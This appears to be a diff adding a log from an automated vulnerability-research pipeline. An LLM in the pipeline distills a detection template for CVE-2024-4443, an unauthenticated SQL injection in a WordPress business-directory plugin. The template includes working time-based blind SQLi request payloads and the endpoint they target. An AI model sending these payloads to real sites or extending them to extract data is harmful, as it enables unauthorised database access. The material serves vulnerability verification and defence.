@@ -1,0 +1,59 @@
+2026-08-09 00:42:18,595 - INFO     - Detected GitHub Security Advisory URL: https://github.com/advisories/GHSA-j37f-whq4-vg6v
+2026-08-09 00:42:18,595 - INFO     - Advisory ID: GHSA-j37f-whq4-vg6v
+2026-08-09 00:42:18,595 - INFO     - Fetching via web scraping...
+2026-08-09 00:42:19,928 - INFO     - Found CVE ID(s): CVE-2024-4443
+2026-08-09 00:42:19,932 - INFO     - Successfully extracted content from GitHub Security Advisory via web scraping
+2026-08-09 00:42:20,715 - INFO     - Fetching content from URL using undetected-chromedriver: https://plugins.trac.wordpress.org/browser/business-directory-plugin/trunk/includes/fields/class-fieldtypes-select.php#L110...
+2026-08-09 00:42:39,243 - INFO     - Fetching content from URL using undetected-chromedriver: https://plugins.trac.wordpress.org/changeset/3089626...
+2026-08-09 00:42:56,662 - INFO     - Fetching content from URL using undetected-chromedriver: https://www.wordfence.com/threat-intel/vulnerabilities/id/982fb304-08d6-4195-97a3-f18e94295492?source=cve...
+2026-08-09 00:43:13,798 - INFO     - Found CVE ID(s): CVE-2024-4443, CVE-2026-61959, CVE-2026-57326, CVE-2026-57328, CVE-2026-57339, CVE-2026-1656, CVE-2026-2576, CVE-2025-64630, CVE-2025-67596, CVE-2025-64219, CVE-2024-13887
+2026-08-09 00:43:24,369 - INFO     - Requesting LLM to distill thought-template...
+2026-08-09 00:43:28,244 - INFO     - Distilled thought-template:
+### Vulnerability Class: Unauthenticated SQL Injection in Business Directory Plugin – Easy Listing Directories for WordPress <= 6.4.2 (CVE-2024-4443, CWE-89)
+
+**Core Principle / Root Cause**: The fundamental weakness lies in the lack of sufficient parameter escaping and proper query preparation when handling user-supplied input. Specifically, the application takes input from the `listingfields` parameter and dynamically constructs SQL queries without appropriately sanitizing or parameterizing the values, allowing unauthenticated attackers to manipulate the database query structure.
+
+**Attack Pattern / Methodology**:
+- **HTTP Endpoint**: The vulnerability is exposed via the plugin's search functionality endpoint (`/business-directory/`) using specific query parameters (`dosrch=1`, `q=`, `wpbdp_view=search`).
+- **Payload Structure**: The attack vector leverages array-based parameter manipulation in PHP (e.g., `listingfields[{{Injection payload}}][1]=`). Because the key representing the field identifier is not properly escaped before being processed in the search query building logic (`WPBDP__Listing_Search`), malicious SQL fragments can be injected directly into the query tree traversal.
+- **Exploitation Technique**: Since error messages or direct data output may not be immediately visible, attackers rely on time-based blind SQL injection techniques (such as conditional `sleep()` statements) to infer database contents or verify vulnerability presence.
+
+**Detection / Verification Strategy**:
+1. Identify WordPress installations running the Business Directory Plugin – Easy Listing Directories <= 6.4.2.
+2. Send a baseline request to the search endpoint to observe normal timing and response behavior:
+   ```http
+   GET /business-directory/?dosrch=1&q=&wpbdp_view=search&listingfields[1]= HTTP/1.1
+   Host: <Target-Host>
+   ```
+3. Test for time-based blind SQL injection by injecting a conditional sleep statement into the `listingfields` array key, comparing response latency between true and false conditions:
+   - **False Condition (No Delay expected):**
+     ```http
+     GET /business-directory/?dosrch=1&q=&wpbdp_view=search&listingfields[+or+sleep(if(1=0,5,0))+))--+-][1]= HTTP/1.1
+     Host: <Target-Host>
+     ```
+   - **True Condition (Delay of ~5 seconds expected):**
+     ```http
+     GET /business-directory/?dosrch=1&q=&wpbdp_view=search&listingfields[+or+sleep(if(1=1,5,0))+))--+-][1]= HTTP/1.1
+     Host: <Target-Host>
+     ```
+
+**Concrete Example Analysis**:
+- **Call Stack Context**: The execution trace shows that the search request is parsed and handled via the `WPBDP__Listing_Search` class methods:
+  ```text
+  WPBDP__Listing_Search->execute (\business-directory-plugin\includes\helpers\class-listing-search.php:88)
+  WPBDP__Listing_Search->_traverse_tree (\business-directory-plugin\includes\helpers\class-listing-search.php:185)
+  WPBDP__Listing_Search->__construct (\business-directory-plugin\includes\helpers\class-listing-search.php:35)
+  WPBDP__Listing_Search::parse_request (\business-directory-plugin\includes\helpers\class-listing-search.php:214)
+  WPBDP__Listing_Search::from_request (\business-directory-plugin\includes\helpers\class-listing-search.php:210)
+  WPBDP__Views__Search->dispatch (\business-directory-plugin\includes\controllers\pages\class-search.php:54)
+  ```
+- **Exploit Payloads**: 
+  - Normal request format:
+    ```text
+    <Host>/business-directory/?dosrch=1&q=&wpbdp_view=search&listingfields[1]=
+    ```
+  - Malicious time-based payload (True condition causing a 5-second delay):
+    ```text
+    <Host>/business-directory/?dosrch=1&q=&wpbdp_view=search&listingfields[+or+sleep(if(1=1,5,0))+))--+-][1]=
+    ```
+- **Why it works**: The array keys passed within `listingfields[...]` are incorporated into the internal search tree construction (`_traverse_tree`) without sufficient sanitization. By breaking out of the intended query syntax using SQL comment sequences (`--+-`) and injecting conditional logic like `or sleep(...)`, an unauthenticated user can force the database engine to execute arbitrary time delays, confirming the injection flaw and laying the groundwork for data extraction.
